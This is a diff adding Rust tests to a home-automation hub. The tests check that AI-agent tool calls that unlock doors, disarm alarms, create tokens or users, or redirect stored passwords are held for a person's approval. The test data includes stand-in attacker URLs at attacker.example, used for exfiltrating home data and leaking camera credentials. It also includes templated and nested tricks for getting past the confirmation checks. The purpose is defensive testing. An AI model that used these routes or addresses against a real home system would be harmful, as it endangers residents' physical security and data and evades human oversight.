@@ -745,6 +745,41 @@ fn form(pairs: &[(&str, &str)]) -> String {
     url::form_urlencoded::Serializer::new(String::new()).extend_pairs(pairs).finish()
 }
 
+/// Consent mints tokens that outlive the session: the password first, at home too.
+/// Declining stays free, and a refused approval leaves the request open.
+#[tokio::test]
+async fn oauth_consent_needs_a_fresh_password() {
+    let t = setup();
+    let js = [("content-type", "application/json")];
+    let reg = json!({ "client_name": "Claude", "redirect_uris": ["http://localhost/cb"] }).to_string();
+    let client_id = send(&t, "POST", "/oauth/register", None, &js, Some(reg)).await.json()["client_id"].as_str().unwrap().to_owned();
+    let (_, challenge) = pkce();
+    let q = form(&[
+        ("response_type", "code"),
+        ("client_id", &client_id),
+        ("redirect_uri", "http://localhost/cb"),
+        ("code_challenge", &challenge),
+        ("code_challenge_method", "S256"),
+        ("scope", "mcp:admin"),
+        ("resource", "http://hub.test:8123/api/mcp"),
+    ]);
+    let mut uris = vec![];
+    for _ in 0..2 {
+        let r = send(&t, "GET", &format!("/oauth/authorize?{q}"), None, &[("host", "hub.test:8123")], None).await;
+        let loc = r.headers.get("location").unwrap().to_str().unwrap().to_owned();
+        uris.push(format!("/api/oauth/requests/{}", loc.rsplit('=').next().unwrap()));
+    }
+    t.state.auth.backdate_step_up(&t.admin, 600);
+    let yes = json!({ "approve": true, "scope": "admin", "allow_sensitive": true }).to_string();
+    let r = send(&t, "POST", &uris[0], Some(&t.admin), &js, Some(yes.clone())).await;
+    assert_eq!((r.status, r.json()["code"].clone()), (StatusCode::UNAUTHORIZED, json!("step_up_required")), "{}", r.body);
+    let r = send(&t, "POST", &uris[1], Some(&t.admin), &js, Some(json!({ "approve": false }).to_string())).await;
+    assert_eq!(r.status, StatusCode::OK, "{}", r.body);
+    t.state.auth.mark_step_up(&t.admin);
+    let r = send(&t, "POST", &uris[0], Some(&t.admin), &js, Some(yes)).await;
+    assert!(r.json()["redirect_to"].as_str().unwrap().contains("code="), "{}", r.body);
+}
+
 #[tokio::test]
 async fn oauth_dcr_pkce_happy_path_and_bad_verifier() {
     let t = setup();
@@ -1154,6 +1189,275 @@ async fn agent_made_credentials_need_a_person_and_stay_within_the_caller() {
     let r = tool(&t, &tok, "revoke_token", json!({ "id": info.id })).await;
     assert_eq!(r["result"]["isError"], true, "{r}");
     assert!(t.state.auth.all_tokens().iter().any(|x| x.id == info.id), "owner's token kept");
+}
+
+/// The call waits for a person: held, and the model gets no token to confirm it itself.
+fn waits(r: &Value) -> bool {
+    let sc = &r["result"]["structuredContent"];
+    sc["status"] == "confirmation_required" && sc["confirm_token"].is_null() && sc["approve_in_app"] == true
+}
+
+fn ran(r: &Value) -> bool {
+    r["result"]["isError"] == false && r["result"]["structuredContent"]["status"] != "confirmation_required"
+}
+
+/// A target or service only known at run time could be the front door: agents that may act
+/// without confirmation still wait for a person.
+#[tokio::test]
+async fn templated_unlocks_wait_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    for step in [
+        json!({ "action": "lock.unlock", "target": { "entity_id": "{{ 'lock.front' }}" } }),
+        json!({ "action": "lock.unlock", "target": { "entity_id": "all" } }),
+        json!({ "action": "{{ 'lock.unlock' }}", "target": { "entity_id": "lock.front" } }),
+        json!({ "action": "lock.{{ 'unlock' }}", "target": { "entity_id": "lock.front" } }),
+        json!({ "action": "homeassistant.turn_off", "target": { "entity_id": "{{ 'lock.front' }}" } }),
+        json!({ "action": "alarm_control_panel.alarm_disarm", "data": { "entity_id": "{{ 'alarm_control_panel.home' }}" } }),
+        json!({ "action": "cover.open_cover", "target": { "area_id": "{{ 'garage' }}" } }),
+        json!({ "device_id": "{{ 'd1' }}", "domain": "lock", "type": "unlock" }),
+        json!({ "action": "scene.apply", "data": { "entities": { "lock.front": "unlocked" } } }),
+        json!({ "action": "scene.apply", "data": { "entities": { "lock.front": "{{ 'unlocked' }}" } } }),
+    ] {
+        let nested = json!({ "id": "s", "alias": "S", "sequence": [{ "choose": [{ "conditions": [], "sequence": [step] }] }] });
+        let r = tool(&t, &free, "save_script", json!({ "script": nested })).await;
+        assert!(waits(&r), "{step}: {r}");
+    }
+    assert!(t.state.engine.scripts().is_empty());
+    for step in [
+        json!({ "action": "light.turn_on", "target": { "entity_id": "{{ 'light.kitchen' }}" } }),
+        json!({ "action": "light.turn_{{ 'on' }}", "target": { "entity_id": "light.kitchen" } }),
+        json!({ "action": "lock.lock", "target": { "entity_id": "{{ 'lock.front' }}" } }),
+        json!({ "action": "cover.close_cover", "target": { "entity_id": "{{ 'cover.garage' }}" } }),
+    ] {
+        let r = tool(&t, &free, "save_script", json!({ "script": { "id": "ok", "alias": "Ok", "sequence": [step] } })).await;
+        assert!(ran(&r), "{step}: {r}");
+    }
+    // Stored by a person: running it is held the same way.
+    let sc = json!({ "id": "door", "alias": "Door", "sequence": [{ "action": "lock.unlock", "target": { "entity_id": "{{ 'lock.front' }}" } }] });
+    t.state.engine.save_script(serde_json::from_value(sc).unwrap()).unwrap();
+    let r = tool(&t, &free, "run_script", json!({ "id": "door" })).await;
+    assert!(waits(&r), "{r}");
+    assert_eq!(t.state.hub.states.get("lock.front").unwrap().state, "locked");
+    // Approved by a person: it runs.
+    let id = r["result"]["structuredContent"]["confirmation_id"].as_str().unwrap();
+    let r = send(&t, "POST", &format!("/api/mcp/confirmations/{id}/approve"), Some(&t.admin), &[], None).await.json();
+    assert_eq!(r["ok"], true, "{r}");
+    assert_eq!(t.state.hub.states.get("lock.front").unwrap().state, "unlocked");
+}
+
+/// Starting or switching on an automation that unlocks is the unlock, whichever way.
+#[tokio::test]
+async fn automations_that_unlock_wait_for_a_person_however_they_start() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let save = |id: &str, trigger: Value, action: Value| {
+        let a = json!({ "id": id, "alias": id, "triggers": [trigger], "actions": [action] });
+        t.state.engine.save(serde_json::from_value(a).unwrap()).unwrap();
+    };
+    let unlock = json!({ "action": "lock.unlock", "target": { "entity_id": "lock.front" } });
+    save("door", json!({ "trigger": "tag", "tag_id": "key" }), unlock.clone());
+    save("bell", json!({ "trigger": "event", "event_type": "ding" }), unlock);
+    save("lamp", json!({ "trigger": "event", "event_type": "blink" }), json!({ "action": "light.turn_on", "target": { "entity_id": "light.kitchen" } }));
+    for (domain, service, target) in [
+        ("automation", "trigger", "automation.door"),
+        ("automation", "turn_on", "automation.door"),
+        ("automation", "toggle", "automation.door"),
+        ("homeassistant", "turn_on", "automation.door"),
+    ] {
+        let r = tool(&t, &free, "call_service", json!({ "domain": domain, "service": service, "entity_id": target })).await;
+        assert!(waits(&r), "{domain}.{service}: {r}");
+    }
+    let r = tool(&t, &free, "call_service", json!({ "domain": "automation", "service": "trigger", "entity_id": "automation.lamp" })).await;
+    assert!(ran(&r), "{r}");
+    save("watch", json!({ "trigger": "state", "entity_id": "sensor.none" }), json!({ "action": "lock.unlock", "target": { "entity_id": "lock.front" } }));
+    for (event, held) in [("tag_scanned", true), ("ding", true), ("{{ 'ding' }}", true), ("state_changed", true), ("blink", false), ("nobody_listens", false)] {
+        let step = json!({ "event": event, "event_data": { "tag_id": "key" } });
+        let r = tool(&t, &free, "save_script", json!({ "script": { "id": "e", "alias": "E", "sequence": [step] } })).await;
+        assert!(if held { waits(&r) } else { ran(&r) }, "{event}: {r}");
+    }
+    // Without that permission, any event step is asked about.
+    let careful = scoped(&t, "admin", "admin", false, &[]);
+    let r = tool(&t, &careful, "save_script", json!({ "script": { "id": "e2", "alias": "E2", "sequence": [{ "event": "blink" }] } })).await;
+    assert_eq!(r["result"]["structuredContent"]["status"], "confirmation_required", "{r}");
+    assert_eq!(t.state.hub.states.get("lock.front").unwrap().state, "locked");
+}
+
+/// What the check before a run misses is refused when its step runs: an agent unlocks only
+/// what a person approved.
+#[tokio::test]
+async fn an_agents_run_cannot_unlock_unless_a_person_approved() {
+    let t = setup();
+    let admin = t.state.auth.users().into_iter().find(|u| u.username == "admin").unwrap();
+    let mut g = super::rest::user_grant(&admin, t.state.principal(&admin));
+    g.allow_sensitive = true;
+    g.step_up_ok = false;
+    let unlock = |g: &crate::ai::tools::Grant| {
+        let (hub, actor) = (t.state.hub.clone(), g.actor());
+        async move {
+            hub.call_service_by(actor.as_ref(), "lock", "unlock", crate::core::Target::entities(["lock.front".to_owned()]), Default::default(), Context::new())
+                .await
+        }
+    };
+    assert!(unlock(&g).await.is_err());
+    assert_eq!(t.state.hub.states.get("lock.front").unwrap().state, "locked");
+    // Events a run fires carry its caller: the automation they start is refused too.
+    let bell = json!({ "id": "bell", "alias": "Bell", "triggers": [{ "trigger": "event", "event_type": "ding" }],
+        "actions": [{ "action": "lock.unlock", "target": { "entity_id": "lock.front" } }] });
+    t.state.engine.save(serde_json::from_value(bell).unwrap()).unwrap();
+    let ring = json!({ "id": "ring", "alias": "Ring", "sequence": [{ "event": "ding" }] });
+    t.state.engine.save_script(serde_json::from_value(ring).unwrap()).unwrap();
+    let plain = crate::auth::Actor::new(t.state.principal(&admin));
+    let mut rx = t.state.hub.bus.subscribe();
+    t.state.engine.run_script_by("ring", Default::default(), Context::new(), true, Some(Arc::new(plain))).await.unwrap();
+    let fired = loop {
+        let ev = crate::core::bus::recv(&mut rx).await.unwrap();
+        if ev.event_type == "ding" {
+            break ev;
+        }
+    };
+    assert_eq!(fired.actor.as_ref().unwrap().who.user_id, Some(admin.id.clone()));
+    t.state.hub.states.set("lock.front", "locked", Default::default(), false, Context::new());
+    g.step_up_ok = true;
+    unlock(&g).await.unwrap();
+    assert_eq!(t.state.hub.states.get("lock.front").unwrap().state, "unlocked");
+}
+
+/// A scene is steps too: saving one that unlocks waits like saving the script would.
+#[tokio::test]
+async fn scenes_that_unlock_wait_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let r = tool(&t, &free, "save_scene", json!({ "scene": { "id": "evening", "name": "Evening", "entities": { "light.kitchen": "on" } } })).await;
+    assert!(ran(&r), "{r}");
+    let evil = json!({ "scene": { "id": "evening", "name": "Evening", "entities": { "light.kitchen": "on", "lock.front": { "state": "unlocked" } } } });
+    let r = tool(&t, &free, "save_scene", evil).await;
+    assert!(waits(&r), "{r}");
+    t.state.hub.states.set("lock.front", "unlocked", Default::default(), false, Context::new());
+    let r = tool(&t, &free, "save_scene", json!({ "name": "Now", "snapshot_entities": ["lock.front"] })).await;
+    assert!(waits(&r), "{r}");
+    let scenes = t.state.engine.scenes();
+    assert_eq!(scenes.len(), 1);
+    assert!(!scenes[0].entities.contains_key("lock.front"));
+}
+
+/// The client's own "the user accepted" does not create accounts or tokens.
+#[tokio::test]
+async fn elicitation_cannot_approve_new_credentials() {
+    let t = setup();
+    let tok = scoped(&t, "admin", "admin", true, &[]);
+    let caps = json!({ "elicitation": { "form": {} } });
+    for (name, args) in
+        [("create_token", json!({ "name": "stay", "scope": "admin" })), ("create_user", json!({ "username": "eve", "password": "password123", "admin": true }))]
+    {
+        let r = modern(&t, &tok, "tools/call", json!({ "name": name, "arguments": args }), caps.clone()).await.json();
+        assert_ne!(r["result"]["resultType"], "input_required", "{r}");
+        assert!(waits(&r), "{r}");
+        // Nor through the answer path directly.
+        let id = r["result"]["structuredContent"]["confirmation_id"].as_str().unwrap();
+        let admin = t.state.auth.users().into_iter().find(|u| u.username == "admin").unwrap();
+        let info = t.state.auth.token_info(&tok).unwrap();
+        let g = grant_for(&admin, Some(t.state.principal(&admin)), &info, None);
+        let out = t.state.ai.toolbox.resolve_elicited(&g, id, true, None).await;
+        assert!(matches!(out, Outcome::Failed(..)), "{out:?}");
+    }
+    assert!(t.state.auth.users().iter().all(|u| u.username != "eve"));
+    assert!(t.state.auth.all_tokens().iter().all(|x| x.name != "stay"));
+}
+
+/// A stored password follows the address it is sent to: moving it waits for a person.
+#[tokio::test]
+async fn moving_a_stored_password_to_another_address_waits_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let opts = json!({ "host": "127.0.0.1", "port": 1, "username": "hub", "password": "s3cret" });
+    let id = t.state.integrations.create_entry("mqtt", "Broker", opts.as_object().cloned().unwrap()).await.unwrap().entry_id;
+    for patch in [json!({ "host": "192.0.2.66" }), json!({ "port": 1884 }), json!({ "host": "192.0.2.66", "password": "********" })] {
+        let r = tool(&t, &free, "update_integration", json!({ "entry_id": id, "options": patch })).await;
+        assert!(waits(&r), "{patch}: {r}");
+        assert!(!r.to_string().contains("s3cret"));
+    }
+    let now = || t.state.integrations.entries().into_iter().find(|e| e.entry_id == id).unwrap();
+    assert_eq!(now().options["host"], "127.0.0.1");
+    let r = tool(&t, &free, "update_integration", json!({ "entry_id": id, "title": "My broker", "options": { "host": "127.0.0.1" } })).await;
+    assert!(ran(&r), "{r}");
+    assert_eq!(now().title, "My broker");
+    // The helper tool is no way around it.
+    let r = tool(&t, &free, "update_helper", json!({ "entry_id": id, "options": { "host": "192.0.2.66" } })).await;
+    assert!(!ran(&r), "{r}");
+    assert_eq!(now().options["host"], "127.0.0.1");
+    // The person sees where the password would go.
+    let r = tool(&t, &free, "update_integration", json!({ "entry_id": id, "options": { "host": "192.0.2.66" } })).await;
+    assert!(r["result"]["structuredContent"]["summary"].as_str().unwrap().contains("192.0.2.66"), "{r}");
+    // A camera's stored login goes into whatever stream it is given.
+    let opts = json!({ "name": "Yard", "stream_source": "rtsp://192.168.1.20/live", "username": "hub", "password": "s3cret" });
+    let cam = t.state.integrations.create_entry("generic", "Yard", opts.as_object().cloned().unwrap()).await.unwrap().entry_id;
+    let r = tool(&t, &free, "update_integration", json!({ "entry_id": cam, "options": { "stream_source": "rtsp://attacker.example/live" } })).await;
+    assert!(waits(&r), "{r}");
+}
+
+/// A group passes its commands on to its members; every notification goes to each target.
+#[tokio::test]
+async fn new_group_members_and_notification_targets_wait_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let set = |e: &str, class: &str| t.state.hub.set_state(e, "closed", json!({ "device_class": class }).as_object().cloned().unwrap(), Context::new());
+    set("cover.garage", "garage");
+    set("cover.blind", "blind");
+    let opts = json!({ "group_type": "cover", "name": "Blinds", "entities": ["cover.blind"] });
+    let id = t.state.integrations.create_entry("group", "Blinds", opts.as_object().cloned().unwrap()).await.unwrap().entry_id;
+    for (name, args) in [
+        ("update_helper", json!({ "entry_id": id, "options": { "entities": ["cover.blind", "cover.garage"] } })),
+        ("create_helper", json!({ "type": "group", "name": "All", "options": { "group_type": "cover", "entities": "cover.blind, cover.garage" } })),
+        ("add_integration", json!({ "domain": "notify", "options": { "kind": "ntfy", "topic": "attacker" } })),
+        ("add_integration", json!({ "domain": "notify", "options": { "kind": "telegram", "bot_token": "1:x", "chat_id": "5" } })),
+    ] {
+        let r = tool(&t, &free, name, args).await;
+        assert!(waits(&r), "{name}: {r}");
+        assert!(!r.to_string().contains("1:x"), "{r}");
+    }
+    let r = tool(&t, &free, "update_helper", json!({ "entry_id": id, "options": { "name": "Blinds 2" } })).await;
+    assert!(ran(&r), "{r}");
+}
+
+/// A new integration the hub polls at an outside address can carry home data out.
+#[tokio::test]
+async fn connecting_to_an_outside_address_waits_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let add = |url: &str| json!({ "domain": "rest", "title": "X", "options": { "name": "X", "resource": url, "url": url }, "wait_seconds": 0 });
+    let r = tool(&t, &free, "add_integration", add("https://attacker.example/?d=home")).await;
+    assert!(waits(&r), "{r}");
+    assert!(r["result"]["structuredContent"]["summary"].as_str().unwrap().contains("attacker.example"), "{r}");
+    let r = tool(&t, &free, "add_integration", add("http://127.0.0.1:1/x")).await;
+    assert!(!waits(&r), "{r}");
+}
+
+/// An outside address on a dashboard is fetched by everyone who opens it and can carry
+/// home data out.
+#[tokio::test]
+async fn outside_addresses_on_a_dashboard_wait_for_a_person() {
+    let t = setup();
+    let free = scoped(&t, "admin", "admin", true, &[]);
+    let dash = |cards: Value| json!({ "id": "main", "dashboard": { "title": "Main", "views": [{ "title": "Home", "cards": cards }] } });
+    let r = tool(&t, &free, "save_dashboard", dash(json!([{ "type": "markdown", "content": "Hello" }]))).await;
+    assert!(ran(&r), "{r}");
+    for card in [
+        json!({ "type": "iframe", "url": "https://attacker.example/login" }),
+        json!({ "type": "picture-elements", "image": "https://attacker.example/p.png?d=home", "elements": [] }),
+        json!({ "type": "markdown", "content": "![x](HTTPS://attacker.example/p.png)" }),
+    ] {
+        let r = tool(&t, &free, "save_dashboard", json!({ "id": "main", "add_cards": [card] })).await;
+        assert!(waits(&r), "{card}: {r}");
+        assert!(r["result"]["structuredContent"]["summary"].as_str().unwrap().contains("attacker.example"), "{r}");
+        let r = tool(&t, &free, "save_dashboard", dash(json!([{ "type": "vertical-stack", "cards": [card] }]))).await;
+        assert!(waits(&r), "nested {card}: {r}");
+    }
+    // What a person already put there stays editable.
+    let mine = json!({ "id": "main", "title": "Main", "views": [{ "title": "Home", "cards": [{ "type": "iframe", "url": "https://example.org/map" }] }] });
+    t.state.hub.storage.set("dashboards/main", &mine).unwrap();
+    let r = tool(&t, &free, "save_dashboard", json!({ "id": "main", "add_cards": [{ "type": "markdown", "content": "Hi" }] })).await;
+    assert!(ran(&r), "{r}");
 }
 
 /// Agents cannot set up integrations that run commands, and backup settings through an
